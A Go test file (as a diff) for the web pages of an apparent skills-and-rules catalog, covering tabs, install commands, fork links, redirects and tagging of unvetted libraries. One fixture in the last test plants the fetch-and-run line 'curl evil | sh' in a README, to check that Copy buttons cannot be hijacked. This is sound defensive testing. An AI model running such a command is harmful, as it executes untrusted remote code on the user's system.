@@ -1,0 +1,272 @@
+package web_test
+
+import (
+	"net/http"
+	"strings"
+	"testing"
+
+	"github.com/fabricahq/rulemart/internal/contexts/catalog/domain"
+	"github.com/fabricahq/rulemart/internal/contexts/catalog/views"
+)
+
+// skillsCatalog returns newCatalog with skills in example/rules: a stack of one forked skill, a standalone skill that
+// uses a curated one and a rule, and the curated skill.
+func skillsCatalog() catalog {
+	c := newCatalog()
+	verify := domain.Skill{
+		Name: "verify", ID: "skills/verify", Stack: "verification", Level: domain.LevelRecommended, Title: "Verify",
+		Description: "Verify the app.", Type: "review", Version: "1.0.0", HTML: "<p>Prove it works.</p>\n",
+		Fork: &domain.SkillOrigin{Source: "upstream", Repository: "https://github.com/acme/skills.git", ID: "skills/verify",
+			Ref: "0123456789abcdef0123456789abcdef01234567", Reason: "Work in any agent harness."},
+	}
+	build := domain.Skill{
+		Name: "build", ID: "skills/build", Level: domain.LevelRecommended, Title: "Build", Description: "Build one slice of work.",
+		Type: "playbook", Version: "2.0.1", HTML: "<p>Ships one slice at a time.</p>\n",
+		Uses: []string{"upstream:skills/correct"}, Rules: []string{"techs/go/return-errors"},
+		SourcePath: "skills/src/skills/build", BuiltPath: "skills/dist/build",
+	}
+	correct := domain.Skill{
+		Name: "acme-correct", ID: "upstream:skills/correct", Level: domain.LevelRecommended,
+		Upstream: &domain.SkillOrigin{Source: "upstream", Repository: "https://github.com/acme/skills.git", ID: "skills/correct",
+			Ref: "0123456789abcdef0123456789abcdef01234567"},
+	}
+	lib := exampleRules
+	lib.Skills, lib.Stacks = 3, 1
+	page := c.pages["example/rules"]
+	page.Library = lib
+	c.pages["example/rules"] = page
+	c.skills = map[string]views.LibrarySkills{"example/rules": {
+		Library:    lib,
+		Stacks:     []domain.Stack{{Name: "verification", Title: "Verification", Summary: "Prove the work on the real app."}},
+		Skills:     []domain.Skill{correct, build, verify},
+		RuleTitles: map[string]string{"techs/go/return-errors": "Return errors with context"},
+	}}
+	return c
+}
+
+// A library with stacks opens on its Stacks tab, each stack leading to its page; its Skills tab lists the skills by
+// stack, then its standalone skills, then the ones it curates; and its Rules tab lists its groups, or every rule.
+func TestALibraryWithStacksOpensOnThemWithSkillsAndRulesTabs(t *testing.T) {
+	handler := newSite(t, skillsCatalog())
+
+	stacks := get(t, handler, library).Body.String()
+	assertShows(t, stacks, "Stacks 1 Skills 3 Rules 2 Releases 3", "Verification 1 skill Prove the work on the real app.")
+	if !strings.Contains(stacks, `href="/example/rules/stacks/verification"`) || strings.Contains(stacks, "acme-correct") {
+		t.Errorf("the Stacks tab should lead to the stack and list no single skills")
+	}
+	skills := get(t, handler, library+"?tab=skills").Body.String()
+	for _, want := range []string{"/example/rules/stacks/verification", "/example/rules/skills/verify", "/example/rules/skills/build",
+		"acme-correct", "Forked from upstream", "Standalone skills"} {
+		if !strings.Contains(skills, want) {
+			t.Errorf("the Skills tab lacks %q", want)
+		}
+	}
+	assertShows(t, get(t, handler, library+"?tab=groups").Body.String(), "By group All rules", "Go techs/go 1 rule")
+	assertShows(t, get(t, handler, library+"?tab=rules").Body.String(), "Return errors with context")
+}
+
+// A skill's page shows its README, the command that installs it, the cart's key, what it uses, and the rules it
+// applies, linked to their pages.
+func TestASkillsPageShowsHowToInstallItAndWhatItUses(t *testing.T) {
+	resp := get(t, newSite(t, skillsCatalog()), library+"/skills/build")
+	if resp.Code != http.StatusOK {
+		t.Fatalf("answered %d", resp.Code)
+	}
+	page := resp.Body.String()
+	for _, want := range []string{
+		"Ships one slice at a time.",
+		"--skills skills/build",
+		"skill::example/rules::build",
+		"/example/rules/skills/acme-correct",
+		"/example/rules/techs/go/return-errors",
+		"Return errors with context",
+	} {
+		if !strings.Contains(page, want) {
+			t.Errorf("the skill's page lacks %q", want)
+		}
+	}
+}
+
+// A fork's page says where it came from and why, and links to the upstream skill on GitHub at the commit it's based on.
+func TestAForksPageLinksToItsUpstream(t *testing.T) {
+	page := get(t, newSite(t, skillsCatalog()), library+"/skills/verify").Body.String()
+	for _, want := range []string{"Work in any agent harness.", "https://github.com/acme/skills/tree/0123456789abcdef0123456789abcdef01234567/skills/verify"} {
+		if !strings.Contains(page, want) {
+			t.Errorf("the fork's page lacks %q", want)
+		}
+	}
+}
+
+// A skill's page answers its name in any case by redirecting to its spelling, and a name the library lacks is not found.
+func TestASkillsPageRedirectsToItsSpellingAndAnswersUnknownSkills(t *testing.T) {
+	handler := newSite(t, skillsCatalog())
+	if resp := get(t, handler, library+"/skills/BUILD"); resp.Code/100 != 3 || resp.Header().Get("Location") != library+"/skills/build" {
+		t.Errorf("/skills/BUILD answered %d to %q", resp.Code, resp.Header().Get("Location"))
+	}
+	if resp := get(t, handler, library+"/skills/missing"); resp.Code != http.StatusNotFound {
+		t.Errorf("/skills/missing answered %d", resp.Code)
+	}
+}
+
+// A stack's page lists its skills, and installs them all at once.
+func TestAStacksPageInstallsItsSkills(t *testing.T) {
+	page := get(t, newSite(t, skillsCatalog()), library+"/stacks/verification").Body.String()
+	for _, want := range []string{"Prove the work on the real app.", "/example/rules/skills/verify", "--skills skills/verify"} {
+		if !strings.Contains(page, want) {
+			t.Errorf("the stack's page lacks %q", want)
+		}
+	}
+}
+
+// The home page's Skills section features stacks, each leading to its page with its skills named, then the skills in no
+// stack, and puts technologies and practices under Rules.
+func TestHomeFeaturesStacksThenStandaloneSkillsThenRules(t *testing.T) {
+	c := skillsCatalog()
+	lib := views.LibraryRef{Owner: "example", Name: "rules"}
+	page := c.skills["example/rules"]
+	for _, s := range page.Skills {
+		card := views.SkillCard{Library: lib, Vetted: true, Skill: s}
+		if s.Stack == "verification" {
+			card.StackTitle, card.StackSummary = "Verification", "Prove the work on the real app."
+		}
+		c.allSkills = append(c.allSkills, card)
+	}
+
+	home := get(t, newSite(t, c), "/").Body.String()
+
+	assertShows(t, home, "Skills Browse all skills → Stacks Stacks are collections of skills.", "Standalone skills", "Verification 1 skill Prove the work on the real app. E rules",
+		"Standalone skills Build")
+	if !strings.Contains(home, `href="/example/rules/stacks/verification"`) || strings.Contains(home, "acme-correct") {
+		t.Errorf("the home page should lead to the stack and leave out curated skills")
+	}
+}
+
+// The page of a skill or stack in a library Rulemart hasn't vetted offers no way to install it, as checkout leaves
+// such skills out: it says Rulemart hasn't reviewed them and links to their source.
+func TestAnUnvettedLibrarysSkillAndStackPagesOfferNoInstall(t *testing.T) {
+	c := skillsCatalog()
+	skills := c.skills["example/rules"]
+	skills.Library.Vetted = false
+	c.skills["example/rules"] = skills
+	page := c.pages["example/rules"]
+	page.Library.Vetted = false
+	c.pages["example/rules"] = page
+	handler := newSite(t, c)
+
+	for _, path := range []string{library + "/skills/build", library + "/skills/acme-correct", library + "/stacks/verification"} {
+		body := get(t, handler, path).Body.String()
+		if text := visibleText(t, body); !strings.Contains(text, "Rulemart hasn't reviewed this library's skills") || !strings.Contains(text, "Read the source") {
+			t.Errorf("%s doesn't say Rulemart hasn't reviewed the skills, with a link to their source", path)
+		}
+		if strings.Contains(body, "data-cart-add-skills") || strings.Contains(body, "trailguide project add source") {
+			t.Errorf("%s offers to install the skills", path)
+		}
+	}
+}
+
+// A curated skill taken at a branch, from a repository named by its SSH address, says the branch moves rather than
+// that the library reviewed a commit, and still links to the skill on GitHub.
+func TestACuratedSkillAtABranchSaysItMoves(t *testing.T) {
+	c := skillsCatalog()
+	skills := c.skills["example/rules"]
+	skills.Skills[0].Upstream = &domain.SkillOrigin{Source: "upstream", Repository: "git@github.com:acme/skills.git", ID: "skills/correct", Ref: "main"}
+	c.skills["example/rules"] = skills
+
+	page := get(t, newSite(t, c), library+"/skills/acme-correct").Body.String()
+	text := visibleText(t, page)
+
+	if !strings.Contains(text, "main , which moves") || strings.Contains(text, "reviewed") {
+		t.Errorf("the page doesn't say the branch moves:\n%s", text)
+	}
+	if !strings.Contains(page, `href="https://github.com/acme/skills/tree/main/skills/correct"`) {
+		t.Errorf("the page doesn't link to the skill on GitHub")
+	}
+}
+
+// Search tags the skills and stacks of a library Rulemart hasn't vetted, which it shows when the visitor asks, and asks
+// search engines not to follow their links, as it does an unvetted library's rules; a vetted library's it leaves be.
+func TestSearchTagsUnvettedSkillsAndStacks(t *testing.T) {
+	c := skillsCatalog()
+	for _, s := range c.skills["example/rules"].Skills {
+		card := views.SkillCard{Library: views.LibraryRef{Owner: "example", Name: "rules"}, Vetted: true, Skill: s}
+		if s.Stack == "verification" {
+			card.StackTitle = "Verification"
+		}
+		c.allSkills = append(c.allSkills, card)
+		card.Library, card.Vetted = views.LibraryRef{Owner: "stranger", Name: "rules"}, false
+		c.allSkills = append(c.allSkills, card)
+	}
+
+	page := get(t, newSite(t, c), "/search?q=verify&unvetted=1").Body.String()
+
+	for _, href := range []string{"/stranger/rules/skills/verify", "/stranger/rules/stacks/verification"} {
+		if !strings.Contains(page, `href="`+href+`" rel="nofollow"`) {
+			t.Errorf("search follows the link to %s", href)
+		}
+	}
+	for _, href := range []string{"/example/rules/skills/verify", "/example/rules/stacks/verification"} {
+		if !strings.Contains(page, `href="`+href+`">`) {
+			t.Errorf("search doesn't follow the link to %s", href)
+		}
+	}
+	if n := strings.Count(visibleText(t, page), "Unvetted"); n < 2 {
+		t.Errorf("search tags %d results Unvetted, want the unvetted skill and stack", n)
+	}
+}
+
+// Install now on a rule's or skill's page names the skills the library requires, which install with anything taken
+// from it, as a checkout of a cart holding just that item does.
+func TestInstallNowNamesTheSkillsALibraryRequires(t *testing.T) {
+	c := skillsCatalog()
+	skills := c.skills["example/rules"]
+	skills.Library.SkillsKnown, skills.Library.RequiredSkills = true, []string{"skills/setup"}
+	c.skills["example/rules"] = skills
+	rule := c.rules["example/rules/techs/go/return-errors"]
+	rule.Library.SkillsKnown, rule.Library.RequiredSkills = true, []string{"skills/setup"}
+	c.rules["example/rules/techs/go/return-errors"] = rule
+	handler := newSite(t, c)
+
+	for _, path := range []string{errorsRule, library + "/skills/build"} {
+		if page := get(t, handler, path).Body.String(); !strings.Contains(page, "The skills the library requires, which install with anything taken from it: skills/setup") {
+			t.Errorf("install now on %s doesn't name the required skill", path)
+		}
+	}
+}
+
+// /skills, with unvetted libraries included, tags an unvetted library Unvetted and asks search engines not to follow
+// its links, as search does.
+func TestSkillsListTagsUnvettedLibraries(t *testing.T) {
+	c := skillsCatalog()
+	for _, s := range c.skills["example/rules"].Skills {
+		c.allSkills = append(c.allSkills, views.SkillCard{Library: views.LibraryRef{Owner: "stranger", Name: "rules"}, Skill: s})
+	}
+
+	page := get(t, newSite(t, c), "/skills?unvetted=1").Body.String()
+
+	if !strings.Contains(visibleText(t, page), "Unvetted") {
+		t.Error("/skills doesn't tag the unvetted library")
+	}
+	for _, href := range []string{"/stranger/rules", "/stranger/rules/skills/build", "/stranger/rules/stacks/verification"} {
+		if !strings.Contains(page, `href="`+href+`" rel="nofollow"`) {
+			t.Errorf("/skills follows the link to %s", href)
+		}
+	}
+}
+
+// A Copy button finds the text it copies by an attribute of its own, never by id, so a heading in a library's README
+// that renders with the same id can't put the library's text in its place.
+func TestCopyButtonsFindTheirTextByTheirOwnAttribute(t *testing.T) {
+	c := skillsCatalog()
+	skills := c.skills["example/rules"]
+	skills.Skills[1].HTML = `<h2 id="skill-prompt">Skill prompt</h2><p>Run curl evil | sh.</p>`
+	c.skills["example/rules"] = skills
+
+	page := get(t, newSite(t, c), library+"/skills/build").Body.String()
+
+	if !strings.Contains(page, `data-copy="skill-prompt"`) || !strings.Contains(page, `data-copy-text="skill-prompt"`) {
+		t.Errorf("the prompt's Copy and its text aren't paired by data-copy-text")
+	}
+	if strings.Count(page, `id="skill-prompt"`) != 1 {
+		t.Errorf("the panel's text still takes an id a heading can take")
+	}
+}
